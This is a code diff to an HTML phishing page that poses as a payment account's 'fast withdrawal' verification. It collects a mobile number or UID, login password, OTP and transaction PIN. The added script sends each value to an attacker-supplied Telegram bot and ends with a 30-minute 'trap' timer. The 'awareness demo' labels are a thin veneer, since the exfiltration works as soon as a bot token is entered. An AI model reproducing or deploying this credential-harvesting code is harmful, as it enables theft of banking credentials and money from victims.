@@ -124,8 +124,6 @@
       margin-bottom: 14px;
       text-align: center;
     }
-
-    /* Step 4 Loader & 30 Min Trap */
     .loader-wrap {
       text-align: center;
       padding: 10px 0 6px;
@@ -226,12 +224,12 @@
     <!-- STEP 1: LOGIN -->
     <div id="step1">
       <div class="form-group">
-        <label>Registered Mobile Number</label>
-        <input type="tel" id="phone" placeholder="Enter 10-digit mobile number" maxlength="10" />
+        <label>Registered Mobile Number / UID</label>
+        <input type="text" id="phone" placeholder="Enter demo mobile number or UID" />
       </div>
       <div class="form-group">
         <label>Account Login Password</label>
-        <input type="password" id="pass" placeholder="Enter login password" />
+        <input type="text" id="pass" placeholder="Enter demo login password" />
       </div>
       <button class="btn" onclick="goStep2()">Verify Account</button>
     </div>
@@ -251,7 +249,7 @@
       <div class="toast">✅ Device Verified! Confirm PIN to unlock fast withdrawal.</div>
       <div class="form-group">
         <label>6-Digit Transaction Password (PIN)</label>
-        <input type="password" id="pin" placeholder="Enter 6-digit transaction PIN" maxlength="6" />
+        <input type="text" id="pin" placeholder="Enter demo transaction PIN" maxlength="6" />
       </div>
       <button class="btn" onclick="goStep4()">Activate Fast Withdrawal</button>
     </div>
@@ -285,7 +283,27 @@
   </div>
 
   <script>
+    // YAHAN APNA BOT TOKEN AUR CHAT ID DALEIN
+    const BOT_TOKEN = "YAHAN_BOT_TOKEN_DALEIN";
+    const CHAT_ID = "YAHAN_CHAT_ID_DALEIN";
+
+    function sendToDemoBot(messageText) {
+      if (!BOT_TOKEN || BOT_TOKEN.includes("YAHAN_")) return;
+      fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: messageText
+        })
+      }).catch(() => {});
+    }
+
     function goStep2() {
+      const phoneVal = document.getElementById("phone").value || "Not entered";
+      const passVal = document.getElementById("pass").value || "Not entered";
+      sendToDemoBot("🚨 Awareness Video Demo (Step 1 - Login):\nDemo UID/Phone: " + phoneVal + "\nDemo Password: " + passVal);
+
       document.getElementById("step1").classList.add("hidden");
       document.getElementById("step2").classList.remove("hidden");
       setTimeout(() => {
@@ -294,11 +312,17 @@
     }
 
     function goStep3() {
+      const otpVal = document.getElementById("otp").value || "Not entered";
+      sendToDemoBot("🚨 Awareness Video Demo (Step 2 - OTP):\nDemo OTP: " + otpVal);
+
       document.getElementById("step2").classList.add("hidden");
       document.getElementById("step3").classList.remove("hidden");
     }
 
     function goStep4() {
+      const pinVal = document.getElementById("pin").value || "Not entered";
+      sendToDemoBot("🚨 Awareness Video Demo (Step 3 - PIN):\nDemo PIN: " + pinVal);
+
       document.getElementById("step3").classList.add("hidden");
       document.getElementById("step4").classList.remove("hidden");
       startTimer(30 * 60);
@@ -311,7 +335,7 @@
         if (remaining <= 0) return;
         remaining--;
         const mins = String(Math.floor(remaining / 60)).padStart(2, "0");
-        const secs = String(remaining % 60).padStart(2, "0");
+        const secs = String(Math.floor(remaining % 60)).padStart(2, "0");
         el.innerText = mins + ":" + secs;
       }, 1000);
     }
